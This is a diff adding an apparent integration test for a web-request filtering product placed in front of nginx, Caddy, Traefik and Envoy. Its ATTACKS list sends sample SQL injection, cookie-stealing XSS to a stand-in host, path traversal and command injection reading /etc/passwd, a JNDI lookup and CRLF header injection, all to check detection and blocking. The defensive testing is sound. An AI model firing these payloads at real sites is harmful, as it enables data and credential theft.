@@ -1,0 +1,376 @@
+"""The web door and the web log readers with real nginx, Caddy, Traefik and Envoy.
+
+Each server has three sites in front of the same small shop:
+  closed  asks the door and refuses when nobody answers
+  open    asks the door and lets pass when nobody answers (Traefik cannot do that)
+  plain   does not ask; here only the log reader sees the request
+
+Needs: docker with host networking, root, ONESEC_BIN, and graphql-core for the
+GraphQL server (tests/real/graphql-requirements.txt).
+"""
+import http.client
+import json
+import os
+import signal
+import socket
+import statistics
+import subprocess
+import tempfile
+import threading
+import time
+import urllib.parse
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+import graphql
+
+from lib import Engine, check, free_port, run_row, sh, wait
+
+ROW = "WEB-DOOR"
+IMAGES = {
+    "nginx": "nginx:1.31.2-alpine@sha256:54f2a904c251d5a34adf545a72d32515a15e08418dae0266e23be2e18c66fefa",
+    "caddy": "caddy:2.11.9-alpine@sha256:003a97808e781aa9f7e75cc2f43d34d461099031faf5e20faefb9f61126836f0",
+    "traefik": "traefik:v3.8.3@sha256:1b619d8d1a5b81c0669c88bb131d09e8fbf578f5105e6d4bc516121ef7db0a09",
+    "envoy": "envoyproxy/envoy:v1.39.6@sha256:1fde8efee875e4e4f6a39a90fe49d9338e1caacce5762034ef9fb4bbb9ad6aed",
+}
+WORK = tempfile.mkdtemp(prefix="door-")
+LOGS = os.path.join(WORK, "logs")
+DOOR, APP = free_port(), free_port()
+PORTS = {name: {site: free_port() for site in ("closed", "open", "plain")} for name in IMAGES}
+MODULES = {"injection_shield": {}, "api_fortress": {"graphql_max_cost": 50000}}
+# Every server gets its own visitors, so that an alert tells where it comes from.
+VISITOR = {name: {"door": f"127.0.{i}.2", "plain": f"127.0.{i}.3", "forger": f"127.0.{i}.4"} for i, name in enumerate(IMAGES, 1)}
+FORGED = "198.51.100.77"
+
+ATTACKS = {
+    "SQL": ("/products?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users--", {}),
+    "script": ("/search?q=%3Cscript%3Efetch(%27//x.example/%27%2Bdocument.cookie)%3C/script%3E", {}),
+    "file": ("/download?file=../../../../etc/passwd", {}),
+    "command": ("/ping?host=127.0.0.1%3Bcat%20/etc/passwd", {}),
+    "lookup in a header": ("/", {"User-Agent": "${jndi:ldap://x.example/a}"}),
+    "head line": ("/go?next=/a%0d%0aSet-Cookie:%20session=1", {}),
+}
+ORDINARY = [
+    ("/", {}), ("/products?category=chairs&sort=price&page=2", {}), ("/search?q=Peter%27s+select+chairs+from+Norway", {}),
+    ("/search?q=5+%3C+7+and+9+%3E+2", {}), ("/blog/how-to-drop-a-table-saw", {}), ("/login?next=%2Fcart", {}), ("/files/report%202026.pdf", {}),
+    ("/search?q=%C3%A4pfel", {"Cookie": "session=5f2b8c1d9e; theme=dark"}), ("/go?url=https%3A%2F%2Fshop.example%2Fa.php", {}), ("/api/items/7", {"Authorization": "Bearer abc.def.ghi"}),
+]
+reached = []
+
+schema = graphql.build_schema("""
+type Query { users(first: Int = 10): [User!]! }
+type User { id: ID! name: String posts(first: Int = 10): [Post!]! }
+type Post { id: ID! title: String }
+""")
+
+
+class Root:
+    def users(self, _info, first):
+        return [{"id": i, "name": f"user {i}", "posts": lambda _info, first: [{"id": n, "title": "t"} for n in range(first)]} for i in range(first)]
+
+
+class Shop(BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+
+    def answer(self):
+        body = self.rfile.read(int(self.headers.get("Content-Length") or 0))
+        reached.append(f"{self.command} {self.path} {body[:200]}")
+        url = urllib.parse.urlsplit(self.path)
+        text = b"ok\n"
+        if url.path == "/graphql":
+            query = json.loads(body)["query"] if body else urllib.parse.parse_qs(url.query)["query"][0]
+            done = graphql.graphql_sync(schema, query, Root())
+            text = json.dumps({"data": done.data, "errors": [e.message for e in done.errors or []]}).encode()
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(text)))
+        self.end_headers()
+        self.wfile.write(text)
+
+    do_GET = do_POST = answer
+
+    def log_message(self, *args):
+        pass
+
+
+def nginx_settings():
+    def site(name, extra):
+        return f"""server {{ listen {PORTS['nginx'][name]};
+  location / {{ auth_request /_onesec; auth_request_set $onesec_request $upstream_http_x_onesec_request;
+    error_page 403 = @refused; proxy_set_header Host $host; proxy_pass http://127.0.0.1:{APP}; }}
+  location @refused {{ default_type text/plain; return 403 "Request refused. Number: $onesec_request\\n"; }}
+  location = /_onesec {{ internal; proxy_pass http://onesec/ask/nginx; proxy_http_version 1.1; proxy_set_header Connection "";
+    proxy_pass_request_body off; proxy_set_header Content-Length ""; proxy_set_header Host $host;
+    proxy_set_header X-Original-URI $request_uri; proxy_set_header X-Original-Method $request_method;
+    proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_connect_timeout 1s; proxy_read_timeout 1s; {extra} }}
+  location @onesec_down {{ return 204; }} }}
+"""
+    return f"""worker_processes 1; error_log /logs/nginx-error.log; pid /tmp/nginx.pid;
+events {{}}
+http {{ access_log /logs/nginx.log combined;
+upstream onesec {{ server 127.0.0.1:{DOOR}; keepalive 16; }}
+{site('closed', '')}{site('open', 'error_page 502 504 = @onesec_down;')}
+server {{ listen {PORTS['nginx']['plain']}; location / {{ proxy_pass http://127.0.0.1:{APP}; }} }}
+}}
+"""
+
+
+def caddy_settings():
+    log = "log {\n output file /logs/caddy.log {\n mode 0644\n }\n format json\n }"
+    ask = f"forward_auth 127.0.0.1:{DOOR} {{\n uri /ask/caddy\n transport http {{\n dial_timeout 1s\n response_header_timeout 1s\n }}\n }}"
+    app = f"reverse_proxy 127.0.0.1:{APP}"
+    ports = PORTS["caddy"]
+    return f"""{{
+ admin off
+ auto_https off
+ persist_config off
+}}
+:{ports['closed']} {{
+ {log}
+ route {{
+ {ask}
+ {app}
+ }}
+}}
+:{ports['open']} {{
+ {log}
+ route {{
+ {ask}
+ {app}
+ }}
+ handle_errors 502 503 504 {{
+ {app}
+ }}
+}}
+:{ports['plain']} {{
+ {log}
+ {app}
+}}
+"""
+
+
+def traefik_settings():
+    app = {"loadBalancer": {"servers": [{"url": f"http://127.0.0.1:{APP}"}]}}
+    return json.dumps({"http": {  # JSON is also YAML
+        "routers": {"closed": {"entryPoints": ["closed"], "rule": "PathPrefix(`/`)", "middlewares": ["onesec"], "service": "app"},
+                    "plain": {"entryPoints": ["plain"], "rule": "PathPrefix(`/`)", "service": "app"}},
+        "middlewares": {"onesec": {"forwardAuth": {"address": f"http://127.0.0.1:{DOOR}/ask/traefik", "forwardBody": True, "maxBodySize": 65536}}},
+        "services": {"app": app}}})
+
+
+def envoy_settings():
+    def cluster(name, port):
+        return {"name": name, "type": "STATIC", "connect_timeout": "1s", "load_assignment": {"cluster_name": name, "endpoints": [
+            {"lb_endpoints": [{"endpoint": {"address": {"socket_address": {"address": "127.0.0.1", "port_value": port}}}}]}]}}
+
+    def listener(site):
+        kind = "type.googleapis.com/envoy.extensions."
+        filters = [{"name": "router", "typed_config": {"@type": kind + "filters.http.router.v3.Router"}}]
+        if site != "plain":
+            filters.insert(0, {"name": "onesec", "typed_config": {
+                "@type": kind + "filters.http.ext_authz.v3.ExtAuthz", "failure_mode_allow": site == "open",
+                "allowed_headers": {"patterns": [{"safe_regex": {"regex": ".*"}}]},
+                "with_request_body": {"max_request_bytes": 65536, "allow_partial_message": True},
+                "http_service": {"server_uri": {"uri": f"http://127.0.0.1:{DOOR}", "cluster": "onesec", "timeout": "1s"}, "path_prefix": "/ask/envoy"}}})
+        fields = {"start_time": "%START_TIME%", "method": "%REQ(:METHOD)%", "path": "%REQ(X-ENVOY-ORIGINAL-PATH?:PATH)%", "response_code": "%RESPONSE_CODE%",
+                  "response_flags": "%RESPONSE_FLAGS%", "bytes_sent": "%BYTES_SENT%", "authority": "%REQ(:AUTHORITY)%", "user_agent": "%REQ(USER-AGENT)%",
+                  "downstream_remote_address": "%DOWNSTREAM_REMOTE_ADDRESS%", "upstream_host": "%UPSTREAM_HOST%"}
+        return {"name": site, "address": {"socket_address": {"address": "127.0.0.1", "port_value": PORTS["envoy"][site]}}, "filter_chains": [{"filters": [
+            {"name": "http", "typed_config": {"@type": kind + "filters.network.http_connection_manager.v3.HttpConnectionManager", "stat_prefix": site,
+             "use_remote_address": True, "http_filters": filters,
+             "access_log": [{"name": "file", "typed_config": {"@type": kind + "access_loggers.file.v3.FileAccessLog", "path": "/logs/envoy.log", "log_format": {"json_format": fields}}}],
+             "route_config": {"virtual_hosts": [{"name": "shop", "domains": ["*"], "routes": [{"match": {"prefix": "/"}, "route": {"cluster": "shop"}}]}]}}}]}]}
+
+    return json.dumps({"static_resources": {"listeners": [listener(s) for s in ("closed", "open", "plain")], "clusters": [cluster("onesec", DOOR), cluster("shop", APP)]}})
+
+
+def start_servers():
+    os.makedirs(LOGS)
+    os.chmod(WORK, 0o755)
+    os.chmod(LOGS, 0o777)
+    for name in IMAGES:
+        open(os.path.join(LOGS, name + ".log"), "w").close()
+        os.chmod(os.path.join(LOGS, name + ".log"), 0o666)
+    parts = {
+        "nginx": (nginx_settings(), "/etc/nginx/nginx.conf", [], []),
+        "caddy": (caddy_settings(), "/etc/caddy/Caddyfile", [], []),
+        "traefik": (traefik_settings(), "/etc/traefik/dynamic.yml", [], [
+            f"--entrypoints.closed.address=127.0.0.1:{PORTS['traefik']['closed']}", f"--entrypoints.plain.address=127.0.0.1:{PORTS['traefik']['plain']}",
+            "--providers.file.filename=/etc/traefik/dynamic.yml", "--accesslog=true", "--accesslog.filepath=/logs/traefik.log", "--accesslog.format=json",
+            "--global.checknewversion=false", "--global.sendanonymoususage=false"]),
+        "envoy": (envoy_settings(), "/etc/envoy/envoy.yaml", ["-e", "ENVOY_UID=0"], ["-c", "/etc/envoy/envoy.yaml", "--log-level", "warning"]),
+    }
+    for name, (text, inside, options, command) in parts.items():
+        path = os.path.join(WORK, name + ".conf")
+        with open(path, "w") as f:
+            f.write(text)
+        os.chmod(path, 0o644)
+        sh("docker", "run", "-d", "--name", "door-" + name, "--network", "host", "-v", f"{path}:{inside}:ro", "-v", f"{LOGS}:/logs", *options, IMAGES[name], *command)
+    for name in IMAGES:
+        if not wait(lambda: up(PORTS[name]["plain"]), 60):
+            raise RuntimeError(f"{name} did not start: {subprocess.run(['docker', 'logs', 'door-' + name], capture_output=True, text=True).stderr[-1500:]}")
+
+
+def up(port):
+    try:
+        return ask(port, "/")[0] == 200
+    except OSError:
+        return False
+
+
+def ask(port, target, headers=None, visitor="127.0.0.1", body=None, method=None):
+    """Send the address line exactly as it stands here."""
+    connection = http.client.HTTPConnection("127.0.0.1", port, timeout=30, source_address=(visitor, 0))
+    try:
+        connection.request(method or ("POST" if body else "GET"), target, body=body, headers={"Host": "shop.example", "User-Agent": "Mozilla/5.0", **(headers or {})})
+        answer = connection.getresponse()
+        return answer.status, answer.read().decode(errors="replace")
+    finally:
+        connection.close()
+
+
+def sites(name):
+    return [s for s in ("closed", "open") if not (name == "traefik" and s == "open")]
+
+
+def found(engine, visitor):
+    return [a for a in engine.alerts() if (a.get("metadata") or {}).get("source_ip") == visitor]
+
+
+def ordinary_everywhere(what):
+    for name in IMAGES:
+        bad = [f"{site} {target}: {status}" for site in sites(name) for target, headers in ORDINARY
+               for status in [ask(PORTS[name][site], target, headers, VISITOR[name]["door"])[0]] if status != 200]
+        check(f"{name}, {what}", not bad, f"{len(ORDINARY) * len(sites(name))} ordinary requests, refused: {bad}")
+
+
+def watching(engine):
+    """The door is on, and nothing is switched to refuse."""
+    ordinary_everywhere("door only reports")
+    time.sleep(3)
+    check("ordinary requests raise no alert", not engine.alerts("injection_shield"), f"{[a['description'] for a in engine.alerts('injection_shield')][:3]}")
+    for name in IMAGES:
+        codes = [ask(PORTS[name]["closed"], target, headers, VISITOR[name]["door"])[0] for target, headers in ATTACKS.values()]
+        check(f"{name}, attacks pass while the door only reports", codes == [200] * len(ATTACKS), f"{codes}")
+        reports = wait(lambda: (lambda rows: rows if len(rows) >= len(ATTACKS) else None)(found(engine, VISITOR[name]["door"])), 20) or found(engine, VISITOR[name]["door"])
+        check(f"{name}, attacks are reported", len(reports) >= len(ATTACKS), f"{len(reports)} alerts for {len(ATTACKS)} attacks")
+        plain = [ask(PORTS[name]["plain"], target, headers, VISITOR[name]["plain"])[0] for target, headers in ATTACKS.values()]
+        in_log = [k for k in ATTACKS if k != "lookup in a header" or name in ("nginx", "caddy", "envoy")]  # Traefik writes no head lines by itself
+        rows = wait(lambda: (lambda rows: rows if len(rows) >= len(in_log) else None)(found(engine, VISITOR[name]["plain"])), 30) or found(engine, VISITOR[name]["plain"])
+        check(f"{name}, log reader", plain == [200] * len(ATTACKS) and len(rows) >= len(in_log),
+              f"{len(rows)} alerts with the visitor's address for {len(in_log)} attacks in the real log")
+    time.sleep(5)
+    for name in IMAGES:
+        rows = [a for a in found(engine, VISITOR[name]["door"]) if a["module"] == "injection_shield"]
+        twice = [a["description"] for a in rows if "web door" not in a["description"]]
+        check(f"{name}, the log line of a reported request raises no second alert", not twice, f"{len(rows)} alerts, second ones: {twice[:2]}")
+    state = engine.get("/api/v1/status")["web_door"]
+    check("status of the door", state["mode"] == "watch" and state["refused"] == 0 and state["reported"] >= len(ATTACKS) * len(IMAGES), json.dumps(state))
+
+
+def blocking(engine):
+    ordinary_everywhere("door refuses attacks")
+    for name in IMAGES:
+        for site in sites(name):
+            reached.clear()
+            answers = [ask(PORTS[name][site], target, headers, VISITOR[name]["door"]) for target, headers in ATTACKS.values()]
+            check(f"{name}, {site}: attacks refused", [s for s, _ in answers] == [403] * len(ATTACKS) and not reached,
+                  f"{dict(zip(ATTACKS, [s for s, _ in answers]))}, reached the shop: {reached}")
+        check(f"{name}, the visitor gets a number", all(any(len(w) == 16 for w in text.replace(".", " ").split()) for _, text in answers), repr(answers[0][1][:160]))
+        ask(PORTS[name]["closed"], ATTACKS["SQL"][0], {"X-Forwarded-For": FORGED, "X-Original-URI": "/", "X-Forwarded-Uri": "/", "X-Original-Method": "GET"}, VISITOR[name]["forger"])
+        rows = wait(lambda: found(engine, VISITOR[name]["forger"]), 15)
+        check(f"{name}, a visitor cannot name somebody else or another page", bool(rows) and not found(engine, FORGED), f"alerts for the real address: {len(rows or [])}, for the invented one: {len(found(engine, FORGED))}")
+        form = b"id=1%27%20UNION%20SELECT%20username,password%20FROM%20users--"
+        status, _ = ask(PORTS[name]["closed"], "/form", {"Content-Type": "application/x-www-form-urlencoded"}, VISITOR[name]["door"], body=form)
+        sees = name in ("traefik", "envoy")
+        check(f"{name}, attack in the body {'refused' if sees else 'not seen, as documented'}", status == (403 if sees else 200), f"status {status}")
+    # A head line that the door cannot read must not open an open site.
+    reached.clear()
+    with socket.create_connection(("127.0.0.1", PORTS["nginx"]["open"]), 10) as raw:
+        raw.sendall(f"GET {ATTACKS['SQL'][0]} HTTP/1.1\r\nHost: shop.example\r\nX-A: \x01\r\nConnection: close\r\n\r\n".encode())
+        line = raw.recv(200).split(b"\r\n")[0].decode(errors="replace")
+    check("nginx, open: a broken head line does not open the door", " 200" not in line and not reached, line)
+    graphql_limits(engine)
+
+
+def graphql_limits(engine):
+    fine = "query($n: Int = 20) { users(first: $n) { id name posts(first: 5) { id title } } }"
+    costly = "{ users(first: 300) { posts(first: 300) { id title } } }"
+    loop = "{ users { ...a } } fragment a on User { name ...b } fragment b on User { id ...a }"
+    times = {}
+    for what, query in (("ordinary", fine), ("costly", costly)):
+        start = time.monotonic()
+        status, text = ask(APP, "/graphql", {"Content-Type": "application/json"}, body=json.dumps({"query": query}).encode())
+        times[what] = time.monotonic() - start
+        check(f"GraphQL server answers the {what} query", status == 200 and json.loads(text)["errors"] == [], f"{times[what] * 1000:.0f} ms")
+    check("the costly query really costs more", times["costly"] > 5 * times["ordinary"], f"{times}")
+    for name, by in (("nginx", "address"), ("envoy", "body"), ("traefik", "body")):
+        def send(query):
+            if by == "address":
+                return ask(PORTS[name]["closed"], "/graphql?query=" + urllib.parse.quote(query), None, VISITOR[name]["door"])[0]
+            return ask(PORTS[name]["closed"], "/graphql", {"Content-Type": "application/json"}, VISITOR[name]["door"], body=json.dumps({"query": query}).encode())[0]
+        got = {"ordinary": send(fine), "schema": send(graphql.get_introspection_query()), "costly": send(costly), "loop": send(loop)}
+        check(f"{name}, GraphQL limits in the {by}", got == {"ordinary": 200, "schema": 200, "costly": 403, "loop": 403}, f"{got}")
+
+
+def not_answering(what, names):
+    for name in names:
+        for site in sites(name):
+            reached.clear()
+            status, _ = ask(PORTS[name][site], "/", None, VISITOR[name]["door"])
+            if site == "open":
+                check(f"{name}, open, {what}: lets pass", status == 200 and bool(reached), f"status {status}")
+            else:
+                check(f"{name}, closed, {what}: refuses", status != 200 and not reached, f"status {status}")
+
+
+def speed(what):
+    for name in IMAGES:
+        row = []
+        for site in ("plain", "closed"):
+            connection = http.client.HTTPConnection("127.0.0.1", PORTS[name][site], timeout=30)
+            took = []
+            for i in range(400):
+                start = time.perf_counter()
+                connection.request("GET", f"/products?category=chairs&page={i}", headers={"Host": "shop.example", "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)", "Cookie": "session=5f2b8c1d9e; theme=dark"})
+                connection.getresponse().read()
+                took.append((time.perf_counter() - start) * 1000)
+            connection.close()
+            took.sort()
+            row.append((statistics.median(took), took[int(len(took) * 0.99)]))
+        print(f"INFO {name}, {what}: without the door {row[0][0]:.2f} ms (99 of 100 under {row[0][1]:.2f}), with the door {row[1][0]:.2f} ms (99 of 100 under {row[1][1]:.2f})", flush=True)
+
+
+def body():
+    shop = ThreadingHTTPServer(("127.0.0.1", APP), Shop)
+    threading.Thread(target=shop.serve_forever, daemon=True).start()
+    start_servers()
+    door = {"enabled": True, "listen": f"127.0.0.1:{DOOR}", "trusted_proxies": ["127.0.0.1"], "time_limit_ms": 500}
+    sources = [{"type": "nginx" if name == "nginx" else "json", "log_path": os.path.join(LOGS, name + ".log"), "tag": name} for name in IMAGES]
+    with Engine(MODULES, {"web_door": door, "collectors": {"enabled": True, "sources": sources}}, name="watch") as engine:
+        time.sleep(3)
+        watching(engine)
+    block = [{"path": "/*", "rules": ["all"]}, {"path": "/graphql", "rules": ["graphql_cost"]}]
+    with Engine(MODULES, {"web_door": {**door, "block": block}}, name="block") as engine:
+        blocking(engine)
+        speed("four servers on one small machine")
+        state = engine.get("/api/v1/status")["web_door"]
+        check("the door was never unsure about an ordinary request", state["unsure"] == 0, json.dumps(state))
+        os.kill(engine.proc.pid, signal.SIGSTOP)
+        try:
+            not_answering("1-SEC hangs", ("nginx", "caddy", "envoy"))
+        finally:
+            os.kill(engine.proc.pid, signal.SIGCONT)
+    not_answering("1-SEC is stopped", IMAGES)
+
+
+def main():
+    try:
+        body()
+    finally:
+        for name in IMAGES:
+            logs = subprocess.run(["docker", "logs", "--tail", "15", "door-" + name], capture_output=True, text=True)
+            print(f"--- {name}\n{(logs.stdout + logs.stderr)[-1500:]}", flush=True)
+            subprocess.run(["docker", "rm", "-f", "door-" + name], capture_output=True)
+
+
+if __name__ == "__main__":
+    run_row(ROW, main)
